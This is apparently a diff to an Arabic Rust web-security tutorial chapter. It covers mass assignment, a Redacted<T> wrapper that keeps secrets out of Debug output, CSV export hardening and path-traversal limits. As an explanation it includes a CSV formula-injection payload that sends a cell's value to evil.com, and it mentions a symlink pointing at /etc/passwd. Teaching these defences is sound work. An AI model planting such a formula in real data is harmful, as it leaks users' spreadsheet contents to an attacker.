@@ -167,25 +167,25 @@ async fn update_profile(
 **نقطة فحص قبل الخطأ القريب:**
 - **رفض الحقول غير المصرَّح بها (`deny_unknown_fields`):** يُعيد `Axum` خطأ `422 Unprocessable Entity` تلقائيًا عند محاولة تمرير `role` أو `tenant_id` داخل `UpdateProfileRequest`.
 - **الجمع بين عزل `DTO` وغلاف `Redacted<T>`:** الأول يمنع الكتابة غير المصرَّح بها (`Mass Assignment`)، والثاني يمنع تسريب الأسرار في السجلات عند التصحيح.
-- **توقّع الخطأ القريب:** إذا عرّفت `Secret<T>` دون تطبيق `Debug` ثم أضفت `#[derive(Debug)]` على هيكل إعدادات يحتويه، ما الذي يفعله المترجم؟
+- **توقّع الخطأ القريب:** إذا عرّفت `Redacted<T>` دون تطبيق `Debug` ثم أضفت `#[derive(Debug)]` على هيكل إعدادات يحتويه، ما الذي يفعله المترجم؟
 
 ### خطأ قريب (Near-Miss): كشف الأسرار تلقائيًا عبر `#[derive(Debug)]`
 
 ```rust
-struct Secret<T>(T); // لا يطبّق Debug تلقائيًا — يمنع طباعة السر عرضيًا!
+struct Redacted<T>(T); // لا يطبّق Debug تلقائيًا — يمنع طباعة السر عرضيًا!
 
 #[derive(Debug)]
 struct AuthConfig {
-    db_password: Secret<String>, // ❌ خطأ ترجمة E0277: `Secret<String>` doesn't implement `Debug`
+    db_password: Redacted<String>, // ❌ خطأ ترجمة E0277: `Redacted<String>` doesn't implement `Debug`
 }
 
 fn main() {
-    let cfg = AuthConfig { db_password: Secret("s3cr3t!".into()) };
+    let cfg = AuthConfig { db_password: Redacted("s3cr3t!".into()) };
     println!("{cfg:?}");
 }
 ```
 
-**لماذا يفشل؟** عدم اشتقاق `Debug` لنوع `Secret<T>` (أو تطبيقه يدويًا لإرجاع `"[REDACTED]"`) يجبر المترجم على منع طباعة أي هيكل يحتوي أسرارًا في السجلات أو رسائل الخطأ عن طريق الخطأ!
+**لماذا يفشل؟** عدم اشتقاق `Debug` لنوع `Redacted<T>` (أو تطبيقه يدويًا لإرجاع `"[REDACTED]"`) يجبر المترجم على منع طباعة أي هيكل يحتوي أسرارًا في السجلات أو رسائل الخطأ عن طريق الخطأ!
 
 ---
 
@@ -210,7 +210,7 @@ fn main() {
   - **حقن صيغ `CSV` (`CSV Formula Injection`):** إذا أدخل مستخدم اسمه `=HYPERLINK("http://evil.com?d="&A1,"Click")` وصدّره المشرف إلى Excel، ينفّذ Excel الصيغة! الحل هو إضافة بادئة `'` لأي خلية تبدأ بـ `=`, `+`, `-`, `@`, `\t`, `\r`, `\n` (حتى بعد المسافات البادئة).
   - **توافق `CSV` الإنتاجي (`RFC 4180`):** دالة `sanitize_csv_cell` في المختبر تعالج تحييد الصيغ وتفترض تمرير الخلايا عبر مكتبة `CSV` متوافقة مع **`RFC 4180`** (مثل حزمة **`csv`** في Rust) لتوليد علامات التنصيص وهروب الفواصل والأسطر الجديدة؛ لا تبنِ صفوف `CSV` يدويًا بـ `format!("{a},{b}")` لأن السطور الجديدة المضمّنة أو علامات التنصيص تكسر حدود الأعمدة وتفتح حقن صفوف كاملة.
   - **الحل المعماري للتصديرات:** توليد رابط موقَّع مؤقت (`Pre-Signed URL` بمدة 60 ثانية) أو بث الملف عبر الخادم بعد التحقق من `owner_id` و`tenant_id`، مع إزالة الأرقام المتسلسلة (`UUIDv4` عشوائي) وترويسة `Content-Disposition: attachment`.
-  - **حدود الفحص المعجمي للمسارات (`safe_join_relative_path`):** عند تقديم ملفات التصدير أو الأصول المحلية، فحص المسار نصيًا ضد `..` و`/` و`\` وحده **لا يكفي** في ثلاث حالات حقيقية:
+  - **حدود الفحص المعجمي للمسارات:** عند تقديم ملفات التصدير أو الأصول المحلية، فحص المسار نصيًا ضد `..` و`/` و`\` وحده **لا يكفي** في ثلاث حالات حقيقية:
     1. **الروابط الرمزية (`Symlinks`):** وجود رابط رمزي داخل دليل التصديرات يشير إلى `/etc/passwd` يتجاوز الفحص المعجمي الصرف.
     2. **سباق التحقق والاستخدام (`TOCTOU`):** استبدال مجلد فرعي برابط رمزي في الميكروثانية الفاصلة بين `canonicalize()` و`File::open()`؛ الحل الجذري على Linux هو فتح الملف نسبيًا لمقبض الدليل عبر **`openat2(RESOLVE_BENEATH)`** أو استخدام حزمة **`cap-std`** القائمة على القدرات (`Capability-Based FS`).
     3. **أسماء الأجهزة المحجوزة في Windows:** أسماء مثل `CON`, `NUL`, `PRN`, `AUX`, `COM1`–`COM9`, `LPT1`–`LPT9` (حتى مع امتداد مثل `CON.txt` أو `nul.csv`) تسبّب تعليقًا أو سلوكًا غير متوقع على خوادم Windows ويجب رفضها صراحةً قبل الإنشاء/الفتح.
@@ -408,4 +408,4 @@ fn main() {
 - افصل **DTOs** الطلبات والاستجابات بـ **`#[serde(deny_unknown_fields)]`** وأنواع نطاق مقيدة (`NonZeroU64`, `PageLimit`) لمنع **Mass Assignment** وثغرات منطق العمل وكشف جميع المستخدمين.
 - غلّف كل سرّ في **`Redacted<T>`** يحجب القيمة في `Debug`/`Display`، اعزل ملفات الويب العامة عن `.env` و`/.git/` والنسخ الاحتياطية، عقّم خلايا `CSV` ضد حقن الصيغ، وجرّد بيانات `EXIF/GPS` عند رفع الصور.
 
-**المصادر:** [OWASP Authorization Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Authorization_Cheat_Sheet.html)، [OWASP IDOR Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Insecure_Direct_Object_Reference_Prevention_Cheat_Sheet.html)، [PortSwigger Access Control & Business Logic Labs](https://portswigger.net/web-security/access-control)، [Serde Container Attributes (`deny_unknown_fields`)](https://serde.rs/container-attrs.html)، [`docs.rs/secrecy`](https://docs.rs/secrecy/)، [`docs.rs/csv` (RFC 4180)](https://docs.rs/csv/)، [`docs.rs/cap-std` (Capability-Based FS)](https://docs.rs/cap-std/) | **السابق:** [6.1ج استرداد الحسابات والهوية المؤسسية (`Account Recovery`, `ScopedToken` & `Enterprise M2M`)](01c-account-recovery-and-enterprise-identity.md) | **التالي:** [6.3 تزوير الطلبات عبر المواقع والدفاع متعدد الطبقات (`Deep CSRF`, `Clickjacking`, `CORS` & `CSWSH`)](03-csrf-clickjacking-cors-and-cswsh.md) | **الدليل:** [دليل المستوى](./README.md)
+**المصادر:** [OWASP Authorization Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Authorization_Cheat_Sheet.html)، [OWASP IDOR Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Insecure_Direct_Object_Reference_Prevention_Cheat_Sheet.html)، [PortSwigger Access Control & Business Logic Labs](https://portswigger.net/web-security/access-control)، [Serde Container Attributes (`deny_unknown_fields`)](https://serde.rs/container-attrs.html)، [`docs.rs/secrecy`](https://docs.rs/secrecy/)، [`docs.rs/csv` (RFC 4180)](https://docs.rs/csv/)، [`docs.rs/cap-std` (Capability-Based FS)](https://docs.rs/cap-std/) | **السابق:** [6.1ج استرداد الحسابات والهوية المؤسسية (`Account Recovery`, `ActionTicket<K>` & `Enterprise M2M`)](01c-account-recovery-and-enterprise-identity.md) | **التالي:** [6.3 تزوير الطلبات عبر المواقع والدفاع متعدد الطبقات (`Deep CSRF`, `Clickjacking`, `CORS` & `CSWSH`)](03-csrf-clickjacking-cors-and-cswsh.md) | **الدليل:** [دليل المستوى](./README.md)
